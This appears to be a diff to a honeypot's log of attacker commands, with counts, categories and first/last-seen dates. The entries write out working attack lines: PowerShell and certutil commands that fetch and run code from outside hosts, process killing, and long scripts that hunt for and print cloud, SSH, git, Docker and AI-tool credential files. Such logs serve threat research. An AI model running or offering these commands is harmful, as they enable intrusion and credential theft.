@@ -6585,7 +6585,7 @@
     {
       "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_443 https://sync.showopenai.com \u003choneypot\u003e:443",
       "category": "download",
-      "times_seen": 626,
+      "times_seen": 630,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
@@ -6594,7 +6594,7 @@
     {
       "command": "cd /d \"%TEMP%\" \u0026 %SystemRoot%\\System32\\wbem\\wmic.exe process where \"name='cmd.exe'\" get processid,commandline /format:csv \u003e %TEMP%\\cp.txt 2\u003enul",
       "category": "discovery",
-      "times_seen": 510,
+      "times_seen": 513,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
@@ -6603,7 +6603,7 @@
     {
       "command": "taskkill /F /IM powershell.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM pinetsvc.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM inetsvc.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM px.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM runtime-guard.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM PcaSvcdu6o.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM SyncHost.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM iis.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM mshta.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM wscript.exe \u003enul 2\u003e\u00261",
       "category": "execution",
-      "times_seen": 489,
+      "times_seen": 492,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
@@ -6612,7 +6612,7 @@
     {
       "command": "cd /d \"%TEMP%\" \u0026 %SystemRoot%\\System32\\wbem\\wmic.exe process where \"name='cmd.exe'\" get processid,commandline /format:csv \u003e %TEMP%\\sw.txt 2\u003e\u00261",
       "category": "discovery",
-      "times_seen": 447,
+      "times_seen": 450,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-30",
@@ -6630,7 +6630,7 @@
     {
       "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_80 https://sync.showopenai.com \u003choneypot\u003e:80",
       "category": "download",
-      "times_seen": 230,
+      "times_seen": 234,
       "distinct_sources": 1,
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-30",
@@ -7039,6 +7039,24 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-22",
       "last_seen": "2026-12-22",
+      "answered_by": "canned"
+    },
+    {
+      "command": "certutil -urlcache -split -f http://211.37.175.23/sys/host.exe C:\\Users\\Public\\host.exe",
+      "category": "download",
+      "times_seen": 49,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "del /q C:\\Users\\Public\\host.exe",
+      "category": "other",
+      "times_seen": 49,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -14377,6 +14395,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo ==HOST== \u0026 hostname \u0026 echo ==USER== \u0026 whoami \u0026 echo ==TEMP== \u0026 echo %TEMP% \u0026 echo ==ENV== \u0026 set \u0026 echo ==VDIR== \u0026 %SystemRoot%\\System32\\inetsrv\\appcmd.exe list vdir 2\u003e\u00261",
+      "category": "discovery",
+      "times_seen": 9,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "powershell.exe -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command \"$tag='NEMGUARD-\u003cid\u003e';$b='\u003cbase64 blob\u003e';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-\u003cid\u003e');$held=$mx.WaitOne(0);if(!$held){$mx.Dispose();exit};try{iex",
       "category": "other",
       "times_seen": 9,
@@ -14384,6 +14411,15 @@
       "first_seen": "2026-12-13",
       "last_seen": "2026-12-14",
       "answered_by": "llm"
+    },
+    {
+      "command": "type \"C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config\"",
+      "category": "credential access",
+      "times_seen": 9,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
     },
     {
       "command": "type C:\\Windows\\Temp\\err3.txt",
@@ -14431,15 +14467,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "echo ==HOST== \u0026 hostname \u0026 echo ==USER== \u0026 whoami \u0026 echo ==TEMP== \u0026 echo %TEMP% \u0026 echo ==ENV== \u0026 set \u0026 echo ==VDIR== \u0026 %SystemRoot%\\System32\\inetsrv\\appcmd.exe list vdir 2\u003e\u00261",
-      "category": "discovery",
-      "times_seen": 8,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-29",
-      "answered_by": "canned"
-    },
-    {
       "command": "powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAGIAPQBbAEkATwAuAEYAaQBsAGUAXQA6ADoAUgBlAGEAZABBAGwAbABCAHkAdABlAHMAKAAnAEMAOgBcAGkAbgBlAHQAcAB1AGIAXAB3AHcAdwByAG",
       "category": "other",
       "times_seen": 8,
@@ -14476,15 +14503,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "type \"C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config\"",
-      "category": "credential access",
-      "times_seen": 8,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-29",
-      "answered_by": "canned"
-    },
-    {
       "command": "del C:\\inetpub\\wwwroot",
       "category": "other",
       "times_seen": 7,
@@ -14500,6 +14518,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo NEMESIIS_OK",
+      "category": "other",
+      "times_seen": 7,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -14755,6 +14782,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo ==USERS== \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\web.config\" echo \"%u\\web.config\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\appsettings.json\" echo \"%u\\appsettings.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\appsettings.Production.json\" echo \"%u\\appsettings.Production.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\appsettings.Development.json\" echo \"%u\\appsettings.Development.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.env\" echo \"%u\\.env\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.git-credentials\" echo \"%u\\.git-credentials\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.npmrc\" echo \"%u\\.npmrc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.aws\\credentials\" echo \"%u\\.aws\\credentials\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.claude\\.credentials.json\" echo \"%u\\.claude\\.credentials.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.codex\\auth.json\" echo \"%u\\.codex\\auth.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.docker\\config.json\" echo \"%u\\.docker\\config.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.kube\\config\" echo \"%u\\.kube\\config\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.config\\gcloud\\application_default_credentials.json\" echo \"%u\\.config\\gcloud\\application_default_credentials.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\AppData\\Roaming\\gcloud\\application_default_credentials.json\" echo \"%u\\AppData\\Roaming\\gcloud\\application_default_credentials.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.aws\\config\" echo \"%u\\.aws\\config\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.boto\" echo \"%u\\.boto\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.s3cfg\" echo \"%u\\.s3cfg\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.terraform.d\\credentials.tfrc.json\" echo \"%u\\.terraform.d\\credentials.tfrc.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.amplifyrc\" echo \"%u\\.amplifyrc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.config\\configstore\\config.json\" echo \"%u\\.config\\configstore\\config.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.yarnrc\" echo \"%u\\.yarnrc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.pypirc\" echo \"%u\\.pypirc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.netrc\" echo \"%u\\.netrc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.ssh\\id_rsa\" echo \"%u\\.ssh\\id_rsa\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.ssh\\id_ed25519\" echo \"%u\\.ssh\\id_ed25519\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.kube\\config\" echo",
+      "category": "credential access",
+      "times_seen": 6,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
       "category": "other",
       "times_seen": 6,
@@ -14824,15 +14860,6 @@
       "distinct_sources": 3,
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
-      "command": "echo NEMESIIS_OK",
-      "category": "other",
-      "times_seen": 6,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-29",
       "answered_by": "canned"
     },
     {
@@ -16087,6 +16114,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "C:\\Windows\\Temp\\m894c7cda.exe",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "C:\\Windows\\Temp\\m8d178c7a.exe",
       "category": "other",
       "times_seen": 4,
@@ -16120,6 +16156,42 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-26",
       "last_seen": "2026-12-26",
+      "answered_by": "canned"
+    },
+    {
+      "command": "dir /s /b /a-d \"C:\\web\\*\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "dir /s /b /a-d \"C:\\www\\*\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "dir /s /b /a-d \"D:\\web\\*\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "dir /s /b /a-d \"D:\\www\\*\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -16267,20 +16339,74 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo ==FILE %APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt== \u0026 type \"%APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt\" \u0026 echo ==END %APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt== \u0026 echo ==FILE %APPDATA%\\NuGet\\NuGet.Config== \u0026 type \"%APPDATA%\\NuGet\\NuGet.Config\" \u0026 echo ==END %APPDATA%\\NuGet\\NuGet.Config== \u0026 echo ==FILE %APPDATA%\\Microsoft\\UserSecrets\\*\\secrets.json=[redacted] \u0026 type \"%APPDATA%\\Microsoft\\UserSecrets\\*\\secrets.json\" \u0026 echo ==END %APPDATA%\\Microsoft\\UserSecrets\\*\\secrets.json=[redacted] \u0026 echo ==FILE %LOCALAPPDATA%\\Microsoft\\UserSecrets\\*\\secrets.json=[redacted] \u0026 type \"%LOCALAPPDATA%\\Microsoft\\UserSecrets\\*\\secrets.json\" \u0026 echo ==END",
+      "category": "credential access",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ==FILE %USERPROFILE%\\.config\\gcloud\\application_default_credentials.json== \u0026 type \"%USERPROFILE%\\.config\\gcloud\\application_default_credentials.json\" \u0026 echo ==END %USERPROFILE%\\.config\\gcloud\\application_default_credentials.json== \u0026 echo ==FILE C:\\Windows\\System32\\config\\systemprofile\\AppData\\Roaming\\NuGet\\NuGet.Config== \u0026 type \"C:\\Windows\\System32\\config\\systemprofile\\AppData\\Roaming\\NuGet\\NuGet.Config\" \u0026 echo ==END",
+      "category": "credential access",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ==FILE %USERPROFILE%\\.docker\\config.json== \u0026 type \"%USERPROFILE%\\.docker\\config.json\" \u0026 echo ==END %USERPROFILE%\\.docker\\config.json== \u0026 echo ==FILE %USERPROFILE%\\.kube\\config== \u0026 type \"%USERPROFILE%\\.kube\\config\" \u0026 echo ==END %USERPROFILE%\\.kube\\config== \u0026 echo ==FILE %USERPROFILE%\\.claude\\.credentials.json== \u0026 type \"%USERPROFILE%\\.claude\\.credentials.json\" \u0026 echo ==END %USERPROFILE%\\.claude\\.credentials.json== \u0026 echo ==FILE %USERPROFILE%\\.codex\\auth.json== \u0026 type \"%USERPROFILE%\\.codex\\auth.json\" \u0026 echo ==END",
+      "category": "credential access",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ==FILE %USERPROFILE%\\.gitconfig== \u0026 type \"%USERPROFILE%\\.gitconfig\" \u0026 echo ==END %USERPROFILE%\\.gitconfig== \u0026 echo ==FILE %USERPROFILE%\\.git-credentials== \u0026 type \"%USERPROFILE%\\.git-credentials\" \u0026 echo ==END %USERPROFILE%\\.git-credentials== \u0026 echo ==FILE %USERPROFILE%\\.aws\\credentials== \u0026 type \"%USERPROFILE%\\.aws\\credentials\" \u0026 echo ==END %USERPROFILE%\\.aws\\credentials== \u0026 echo ==FILE %USERPROFILE%\\.npmrc== \u0026 type \"%USERPROFILE%\\.npmrc\" \u0026 echo ==END %USERPROFILE%\\.npmrc==",
+      "category": "credential access",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ==FILE C:\\Windows\\Microsoft.NET\\Framework64\\v2.0.50727\\CONFIG\\machine.config== \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework64\\v2.0.50727\\CONFIG\\machine.config\" \u0026 echo ==END C:\\Windows\\Microsoft.NET\\Framework64\\v2.0.50727\\CONFIG\\machine.config== \u0026 echo ==FILE C:\\Windows\\Microsoft.NET\\Framework\\v2.0.50727\\CONFIG\\machine.config== \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework\\v2.0.50727\\CONFIG\\machine.config\" \u0026 echo ==END C:\\Windows\\Microsoft.NET\\Framework\\v2.0.50727\\CONFIG\\machine.config==",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ==FILE C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\machine.config== \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\machine.config\" \u0026 echo ==END C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\machine.config== \u0026 echo ==FILE C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\web.config== \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\web.config\" \u0026 echo ==END C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\web.config==",
+      "category": "credential access",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ==FILE C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\machine.config== \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\machine.config\" \u0026 echo ==END C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\machine.config== \u0026 echo ==FILE C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\web.config== \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\web.config\" \u0026 echo ==END C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\web.config==",
+      "category": "credential access",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo ==FILE C:\\inetpub\\wwwroot\\web.config== \u0026 type \"C:\\inetpub\\wwwroot\\web.config\" \u0026 echo ==END C:\\inetpub\\wwwroot\\web.config== \u0026 echo ==FILE C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\web.config== \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\web.config\" \u0026 echo ==END C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\web.config== \u0026 echo ==FILE C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\web.config== \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\web.config\" \u0026 echo ==END C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\web.config== \u0026 echo ==FILE C:\\inetpub\\wwwroot\\appsettings.json== \u0026 type \"C:\\inetpub\\wwwroot\\appsettings.json\" \u0026 echo ==END C:\\inetpub\\wwwroot\\appsettings.json== \u0026 echo ==FILE C:\\inetpub\\wwwroot\\appsettings.Production.json== \u0026 type \"C:\\inetpub\\wwwroot\\appsettings.Production.json\" \u0026 echo ==END C:\\inetpub\\wwwroot\\appsettings.Production.json== \u0026 echo ==FILE C:\\inetpub\\wwwroot\\.env== \u0026 type \"C:\\inetpub\\wwwroot\\.env\" \u0026 echo ==END",
       "category": "credential access",
       "times_seen": 4,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
-      "last_seen": "2026-12-29",
-      "answered_by": "canned"
-    },
-    {
-      "command": "echo ==USERS== \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\web.config\" echo \"%u\\web.config\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\appsettings.json\" echo \"%u\\appsettings.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\appsettings.Production.json\" echo \"%u\\appsettings.Production.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\appsettings.Development.json\" echo \"%u\\appsettings.Development.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.env\" echo \"%u\\.env\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.git-credentials\" echo \"%u\\.git-credentials\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.npmrc\" echo \"%u\\.npmrc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.aws\\credentials\" echo \"%u\\.aws\\credentials\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.claude\\.credentials.json\" echo \"%u\\.claude\\.credentials.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.codex\\auth.json\" echo \"%u\\.codex\\auth.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.docker\\config.json\" echo \"%u\\.docker\\config.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.kube\\config\" echo \"%u\\.kube\\config\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.config\\gcloud\\application_default_credentials.json\" echo \"%u\\.config\\gcloud\\application_default_credentials.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\AppData\\Roaming\\gcloud\\application_default_credentials.json\" echo \"%u\\AppData\\Roaming\\gcloud\\application_default_credentials.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.aws\\config\" echo \"%u\\.aws\\config\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.boto\" echo \"%u\\.boto\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.s3cfg\" echo \"%u\\.s3cfg\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.terraform.d\\credentials.tfrc.json\" echo \"%u\\.terraform.d\\credentials.tfrc.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.amplifyrc\" echo \"%u\\.amplifyrc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.config\\configstore\\config.json\" echo \"%u\\.config\\configstore\\config.json\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.yarnrc\" echo \"%u\\.yarnrc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.pypirc\" echo \"%u\\.pypirc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.netrc\" echo \"%u\\.netrc\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.ssh\\id_rsa\" echo \"%u\\.ssh\\id_rsa\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.ssh\\id_ed25519\" echo \"%u\\.ssh\\id_ed25519\") \u0026 (for /d %u in (C:\\Users\\*) do @if exist \"%u\\.kube\\config\" echo",
-      "category": "credential access",
-      "times_seen": 4,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-28",
       "last_seen": "2026-12-29",
       "answered_by": "canned"
     },
@@ -18454,6 +18580,42 @@
       "answered_by": "canned"
     },
     {
+      "command": "dir /s /b /a-d \"C:\\web\\.git\\config\" \"C:\\web\\*.zip\" \"C:\\web\\*.bak\" \"C:\\web\\*.old\" \"C:\\web\\*.7z\" \"C:\\web\\*.rar\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "dir /s /b /a-d \"C:\\www\\.git\\config\" \"C:\\www\\*.zip\" \"C:\\www\\*.bak\" \"C:\\www\\*.old\" \"C:\\www\\*.7z\" \"C:\\www\\*.rar\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "dir /s /b /a-d \"D:\\web\\.git\\config\" \"D:\\web\\*.zip\" \"D:\\web\\*.bak\" \"D:\\web\\*.old\" \"D:\\web\\*.7z\" \"D:\\web\\*.rar\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "dir /s /b /a-d \"D:\\www\\.git\\config\" \"D:\\www\\*.zip\" \"D:\\www\\*.bak\" \"D:\\www\\*.old\" \"D:\\www\\*.7z\" \"D:\\www\\*.rar\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "dir C:\\Users\\Public\\wr6.out",
       "category": "discovery",
       "times_seen": 3,
@@ -19129,6 +19291,15 @@
       "answered_by": "llm"
     },
     {
+      "command": "set",
+      "category": "discovery",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "sqlcmd -S \u003choneypot\u003e -U sa -P P@ssw0rd -Q \"select value,value_in_use from sys.configurations where name='show advanced options'\" -h -1 -W",
       "category": "other",
       "times_seen": 3,
@@ -19234,6 +19405,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type \"C:\\inetpub\\temp\\apppools\\DefaultAppPool\\DefaultAppPool.config\"",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-28",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -59080,78 +59260,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "dir /s /b /a-d \"C:\\web\\*\" 2\u003enul",
-      "category": "discovery",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28",
-      "answered_by": "canned"
-    },
-    {
-      "command": "dir /s /b /a-d \"C:\\web\\.git\\config\" \"C:\\web\\*.zip\" \"C:\\web\\*.bak\" \"C:\\web\\*.old\" \"C:\\web\\*.7z\" \"C:\\web\\*.rar\" 2\u003enul",
-      "category": "discovery",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28",
-      "answered_by": "canned"
-    },
-    {
-      "command": "dir /s /b /a-d \"C:\\www\\*\" 2\u003enul",
-      "category": "discovery",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28",
-      "answered_by": "canned"
-    },
-    {
-      "command": "dir /s /b /a-d \"C:\\www\\.git\\config\" \"C:\\www\\*.zip\" \"C:\\www\\*.bak\" \"C:\\www\\*.old\" \"C:\\www\\*.7z\" \"C:\\www\\*.rar\" 2\u003enul",
-      "category": "discovery",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28",
-      "answered_by": "canned"
-    },
-    {
-      "command": "dir /s /b /a-d \"D:\\web\\*\" 2\u003enul",
-      "category": "discovery",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28",
-      "answered_by": "canned"
-    },
-    {
-      "command": "dir /s /b /a-d \"D:\\web\\.git\\config\" \"D:\\web\\*.zip\" \"D:\\web\\*.bak\" \"D:\\web\\*.old\" \"D:\\web\\*.7z\" \"D:\\web\\*.rar\" 2\u003enul",
-      "category": "discovery",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28",
-      "answered_by": "canned"
-    },
-    {
-      "command": "dir /s /b /a-d \"D:\\www\\*\" 2\u003enul",
-      "category": "discovery",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28",
-      "answered_by": "canned"
-    },
-    {
